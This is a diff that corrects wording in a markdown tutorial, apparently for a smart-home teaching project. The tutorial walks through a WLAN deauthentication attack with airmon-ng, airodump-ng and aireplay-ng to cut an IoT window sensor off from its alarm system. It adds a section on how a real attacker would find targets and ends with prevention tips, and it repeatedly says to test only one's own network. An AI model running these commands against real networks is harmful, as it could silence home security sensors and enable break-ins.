@@ -1,22 +1,21 @@
 # Introduction
 
-One Way to disable an iot device is by disconnecting it from the network. If it cant report a status change, like the opening of a window, our security system cant report the change to the system owner. There are two methods to achieve this, one is to complete block the wlan frequencies with a jammer. But this would lead to a widespread disruption in services and be easily detectable by all in the area. A better solution is to selectively block the single device which monitors the window. For that we can use a maintenance frame in the WLAN protocol. This function allows us to tell a device to disconnect from the network. Since the frame doesn't use any encryption, it can be easily faked. By repeatedly sending this frame we essentially execute a denial of service attack on the iot device and block it from reporting back.
+One Way to disable an IoT device is by disconnecting it from the network. If it can't report a status change, like the opening of a window, our security system can't report the change to the system owner. There are two methods to achieve this, one is to block the wlan frequencies completely with a jammer. But this would lead to a widespread disruption in services and be easily detectable by all in the area. A better solution is to selectively block the single device which monitors the window. For that we can use a maintenance frame in the WLAN protocol. This function allows us to tell a device to disconnect from the network. Since the frame doesn't use any encryption, it can be easily faked. By repeatedly sending this frame we essentially execute a denial of service attack on the IoT device and block it from reporting back.
 
 # Prerequisites
 
-1. Your Own test-network with our smart-home example project set up. Never attempt this on a network that you do not own.
-2. The Mac address of your iot device and the BSSID (Mac address) of your router from your testnetwork
-3. A notebook, preferable with a linux system and wlan capable to simulate the attacker and the linux paket aircrack-ng installed
-	You can install it with
-	`sudo apt-get install aircrack-ng`
+1. Your own test network with our smarthome example project setup. Never attempt this on a network that you do not own.
+2. The MAC address of your IoT device and the BSSID (Mac address) of your router from your test network
+3. A notebook, preferable with a Linux system and WLAN capable to simulate the attacker and the Linux packet aircrack-ng installed
+	You can install it with `sudo apt-get install aircrack-ng`
 
 # How to Attack
 
-**Important: Use only your own Testnetwork or Networks you have permission from the Owner to Attack**
+**Important: Use only your own test network or networks you have permission from the owner to attack**
 
-0. run `sudo airmon-ng check` and note down the processes to restart them after you're done with the attack(so that you don't have to restart your computer to get back wifi)
+0. run `sudo airmon-ng check` and note down the processes to restart them after you are done with the attack(so that you don't have to restart your computer to get back wifi)
 
-1. kill all other processes which currently use your wlan adapter.
+1. kill all other processes which currently use your WLAN adapter.
 ```
 > sudo airmon-ng check kill
 
@@ -40,20 +39,20 @@ wlan0     IEEE 802.11  Mode:Master  Tx-Power=31 dBm
           Power Management:on
 ```
 
-it will show you a list of your network interfaces. identify your wlan adapter and note it down. usually the adapter is named wlan0.
+It will show you a list of your network interfaces. Identify your WLAN adapter and note it down. Usually the adapter is called `wlan0`.
 
-3. identify the wlan network
+3. Identify the WLAN network
 run the commands 
 ```
 > sudo airmon-ng start [wlan adapter]
 ```
-This will put you wlan adapter into monitoring mode.
+This will put your WLAN adapter into monitoring mode.
 It might be that your old device vanishes and a new one appears. For example `wlp4s0` might change to `wlp4s0mon`. You should check again with `iwconfig`, and use the monitor device should it appear.
 ```
 > sudo airodump-ng [wlan adapter]
 ```
 
-This will show you a list of all active wlan networks. Note down the BSSID and channel(CH) of your testnetwork. alternatively you can look up the mac address of your network on your router. `airodump-ng` will look something like this:
+This will show you a list of all active WLAN networks. Note down the BSSID and channel(CH) of your test network. Alternatively you can look up the MAC address of your network on your router. `airodump-ng` will look something like this:
 
 ```
  BSSID              PWR  Beacons    #Data, #/s  CH  MB   ENC  CIPHER AUTH ESSID
@@ -69,29 +68,29 @@ This will show you a list of all active wlan networks. Note down the BSSID and c
  00:24:FE:AC:7A:AF  -91        5        0    0   6  54e. WPA2 CCMP   PSK  E_G 
 ```
 
-4. identify the device mac adress.
+4. Identify the device MAC adress.
 
-go to your testnetwork router and look up the mac address of you target device. alternativly you can run `ping [device ip]` and then `arp -a` and the mac address should be listed there.
+Go to your test network router and look up the MAC address of your target device. Alternativly you can run `ping [device ip]` and then `arp -a` and the mac address should be listed there.
 
-4.5 optional? step
+4.5 Optional? step
 
-for me it only worked if you also specify the channel when putting the wlan adapter into monitoring mode, but this might be unnecessary for you:
+For me it only worked if you also specify the channel when putting the WLAN adapter into monitoring mode, but this might be unnecessary for you:
 ```
 sudo airmon-ng stop [WLAN adapter]
 sudo airmon-ng start [WLAN adapter] [Channel]
 ```
 
-5. start the wlan deauthentication attack.
+5. Start the WLAN deauthentication attack.
 
 ```
 > sudo aireplay-ng -D [WLAN adapter] -0 0 -a [MAC-WLAN (BSSID)] -c [MAC iot-device]
 ```
-the iot device  is now blocked. You can stop the attack with strg-c
+The IoT device is now blocked. You can stop the attack by pressing `ctrl-c`
 
-6. getting your wifi back
+6. Getting your wifi back
 
-To get your wlan back after `sudo airmon-ng check kill` sometimes you might have to restart your computer.
-However what worked for me is `sudo airmon-ng stop [WLAN adapter]` to put your device back into managed mode, then `sudo service NetworkManager restart` and `sudo service wpa_supplicant restart`, and possibly restarting other services killed by `sudo airmon-ng check kill`
+To get your WLAN back after `sudo airmon-ng check kill` sometimes you might have to restart your computer.
+However, what worked for me is `sudo airmon-ng stop [WLAN adapter]` to put your device back into managed mode, then `sudo service NetworkManager restart` and `sudo service wpa_supplicant restart`, and possibly restarting other services killed by `sudo airmon-ng check kill`
 
 # Troubleshooting
 ## No such BSSID available
@@ -101,11 +100,11 @@ Should you receive a message like
 13:20:35  Waiting for beacon frame (BSSID: B2:05:25:78:B2:08) on channel 6
 13:20:45  No such BSSID available.
 ```
-you might be listening on the wrong channel. First make sure that all processes on your wlan interface are killed (see Point 1). run the command multiple times until no processes get listed in new trys. set the channel with the command `sudo iwconfig [wlan adapter] channel [channel number]` to the channel you noted down before. retry the attack from point 5.
+you might be listening on the wrong channel. First make sure that all processes on your WLAN interface are killed (see Point 1). run the command multiple times until no processes get listed in new try. Set the channel with the command `sudo iwconfig [wlan adapter] channel [channel number]` to the channel you noted down before. Retry the attack from point 5.
 
 ## My device still works
 
-new model devices either use a diffrent wlan standard wich uses protected maintenace frames or simply ignore (bzw. limit the number of acknowledged) deauthentification frames. In both cases you likely receive an output like this:
+New model devices either use a diffrent WLAN standard which uses protected maintenace frames or simply ignore (or limit the number of acknowledged) deauthentification frames. In both cases you likely receive an output like this:
 
 ```
 13:50:25  Waiting for beacon frame (BSSID: B8:27:EB:84:DF:AB) on channel 5
@@ -122,15 +121,13 @@ new model devices either use a diffrent wlan standard wich uses protected mainte
 13:50:31  Sending 64 directed DeAuth. STMAC: [E0:40:07:FC:1A:6C] [ 0|64 ACKs]
 ```
 
-the low nomber if received acks (here mostly around 0) shows that the send frames are ignored by the device. Congratulations a security feature defeated you.
-
-
+The low number if received ACKs (here mostly around 0) shows that the sent frames are ignored by the device. Congratulations a security feature defeated you.
 
 # How does the attacker do it in the real world?
 
-As you have noticed, to sucessfully attack block the specific device you would need to know the mac adress and the mac adress of the network. For that an atacker would start by Exploring the local networks with a wifi network explorer application. There is a number of free applications available for all Operating systems.
+As you have noticed, to successfully attack and block the specific device you would need to know the MAC adress and the MAC address of the network. For that an attacker would start by exploring the local networks with a wifi network explorer application. There is a number of free applications available for all operating systems.
 
-Once the attacker knows the network and channel said network operates on, the atacker can simply start monitoring the local networks with the command
+Once the attacker knows the network and channel said network operates on, the attacker can simply start monitoring the local networks with the command
 
 `airmon-ng start [wlan-adapter] [channel]`
 
@@ -138,8 +135,8 @@ and save the data on the local machine with
 
 `airodump-ng -c [channel] --bssid [MAC-WLAN (BSSID)]  -w [filename] [wlan-adapter]`
 
-at home the attacker then can use tools like wireshark to analyze the collected data and identify the desired iot devices. This can even e made easier by corralating data, such as a timestamp when the window was opened. Since the mac adress of the device is not encrypted, it can be simply read and the attacker has now evrything to start the attack.
+at home the attacker then can use tools like Wireshark to analyze the collected data and identify the desired IoT devices. This can even be made easier by correlating data, such as a timestamp when the window was opened. Since the MAC address of the device is not encrypted, it can be simply read and the attacker has now everything to start the attack.
 
 # Attack prevention
 
-Use Current WLAN Standards and dissable Support for old Standards whenever possible. Make sure you have good WLAN Radio strenght in areas where you use the WLAN. The attack gets more difficult the stronger the wlan signal is and forces the attacker to start the attack from a closer physical location, thus making it easier to detect. If you suspect such an attack against your network, record your own network traffic and analyse if large amounts of deauthentification packages are beeing send.
+Use state of the art WLAN Standards and disable Support for old standards whenever possible. Make sure you have good WLAN Radio strength in areas where you use WLAN. The attack gets more difficult the stronger the WLAN signal is and forces the attacker to start the attack from a closer physical location, thus making it easier to detect. If you suspect such an attack against your network, record your own network traffic and analyze if large amounts of deauthentification packages are being sent.
